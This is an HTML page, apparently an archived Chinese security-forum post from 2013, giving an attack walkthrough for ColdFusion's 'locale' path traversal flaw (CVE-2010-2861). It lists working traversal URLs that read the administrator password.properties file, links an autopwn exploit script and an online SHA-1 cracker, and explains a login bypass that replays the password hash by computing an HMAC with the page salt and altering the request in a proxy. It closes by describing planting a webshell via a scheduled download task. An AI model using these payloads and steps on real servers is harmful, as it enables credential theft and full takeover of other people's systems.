@@ -1,0 +1,194 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>检测ColdFusion –2.路径遍历漏洞攻略</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>检测ColdFusion –2.路径遍历漏洞攻略</h1>
+
+<div class="meta">
+
+作者：cnssrstar
+
+<br>
+
+发布时间：2013-05-02 22:01:45
+
+<br>
+
+浏览：7979
+
+&nbsp;&nbsp;
+
+评论：25
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">检测ColdFusion –2.路径遍历漏洞攻略</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-05-02 22:01:45</span>
+<span class="meta_comments"><a href="articles-22660.html#comments">25</a></span>
+                        <span class="meta_author"><a href="members-profile-5472.html" title="cnssrstar" rel="author" class="article-meta-data"><i class="fa fa-user"></i>cnssrstar</a></span>
+                        <span class="meta_eyes">7979</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">搜集了下怎么攻击coldfusion，这是系列文章之二，任意文件读取漏洞的利用方法。一是科普，这儿略过。后续的以后再写。<br>
+注：本文亮点不多，但是跳过破解密码直接登录那点，我感觉值得一看。我遇到过两次破解不了密码的了。。<br>
+<br>
+<font size="5">漏洞简介：</font><br>
+<br>
+编号：CVE-2010-2861 APSB10-18<br>
+<br>
+&nbsp; &nbsp; ‘locale’ Path Traversal Vulnerability detected<br>
+<br>
+<font size="5">影响版本：</font><br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;ColdFusion MX6 6.1 base patches&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;ColdFusion MX7 7,0,0,91690 base patches&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;无补丁<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;ColdFusion MX8 8,0,1,195765 base patches&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;ColdFusion MX8 8,0,1,195765 with Hotfix4<br>
+<br>
+查看版本信息tips:<br>
+<br>
+&nbsp; &nbsp; <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ftarget.com%2FCFIDE%2Fadminapi%2Fbase.cfc%3Fwsdl" target="_blank">http://target.com/CFIDE/adminapi/base.cfc?wsdl</a><br>
+<font size="5">漏洞利用：</font><div id="code0"><pre><code class="xhtml">&nbsp; &nbsp; [url]http://target.com/CFIDE/administrator/enter.cfm?locale=..[/url]\..\..\..\..\..\..\..\ColdFusion8\lib\password.properties%00en <br>
+&nbsp; &nbsp; [url]http://target.com/CFIDE/administrator/enter.cfm?locale=..[/url]\..\..\..\..\..\..\..\CFusionMX7\lib\password.properties%00en <br>
+&nbsp; &nbsp; [url]http://target.com/CFIDE/administrator/enter.cfm?locale=..[/url]\..\..\..\..\..\..\..\..\..\JRun4\servers\cfusion\cfusion-ear\cfusion-war\WEB-INF\cfusion\lib\password.properties%00en</code></pre></div>以上是获取CFIDE的密码，其他自行构造。同时，附上一个python利用脚本，可以指定是否是jrun和自动判断版本。<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fcode.google.com%2Fp%2Fcfide-autopwn%2Fdownloads%2Fdetail%3Fname%3Dcfide-autopwn1.1.3.py%26amp%3Bcan%3D2%26amp%3Bq%3D" target="_blank">http://code.google.com/p/cfide-autopwn/downloads/detail?name=cfide-autopwn1.1.3.py&amp;can=2&amp;q=</a><br>
+<br>
+效果如图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/130502215788cbb56b9aedb155.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/130502215788cbb56b9aedb155.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+密码是用sha-1加密过的，可以到<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.md5decrypter.co.uk%2Fsha1-decrypt.aspx" target="_blank">http://www.md5decrypter.co.uk/sha1-decrypt.aspx</a>这儿去破解下<br>
+<br>
+破解出来后直接登录即可。<br>
+<br>
+Tips：如果密码破解不出怎么办？放弃？当然不是，这里有个小技巧。coldfusion的密码在验证的时候，是把输入的密码加salt进行HMAC hash后传给服务器，由服务器去计算后验证。所以这时候我们只要传输过去正确的加密后的密码即可成功进入，而不必在那破密码了。但是问题是如何计算HMAC值。<br>
+<br>
+其实方法很简单，只要用js调用页面里的加密函数即可(页面每30秒刷新一次，所以下手要快)，方法如下，这里我用firebug演示了～：<br>
+<br>
+1.F12调出firebug<br>
+<br>
+2.进入控制台选项<br>
+<br>
+3.在下面输入hex_hmac_sha1(document.loginform.salt.value,"password")&nbsp;&nbsp;password是你获取到的那个加密后的密码<br>
+<br>
+4.回车，得到一个字符串，如下图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/13050221576d4ed21514f74b43.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/13050221576d4ed21514f74b43.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+5.打开burpsuit或者什么的，用来修改数据包用到，这里用tamper data插件，点击start tamper 后点登录，截断修改传送的cfadminPassword值为上面js获取的那个字符串值<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305022200bb48690416cb1dc9.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305022200bb48690416cb1dc9.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+6.一路submit，成功不用解密密码进入后台：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305022157e3078763e14fcd53.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305022157e3078763e14fcd53.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<font size="5"><br>
+后台获取webshell</font><br>
+<br>
+这个简单，添加计划任务后执行，远程下载一个shell到本地目录就OK了。这里就不多说了。<br>
+<br>
+后记：<br>
+<br>
+这个漏洞还算实用，不过大都打补丁了，个人感觉用js绕过解密那步更实用。。。<br>
+<br>
+关于ColdFusion，未完待续。。。。。。。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5472.html"><span>cnssrstar</span></a><span class="posts">27篇文章</span><span class="posts">542篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">做最好的自己！</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
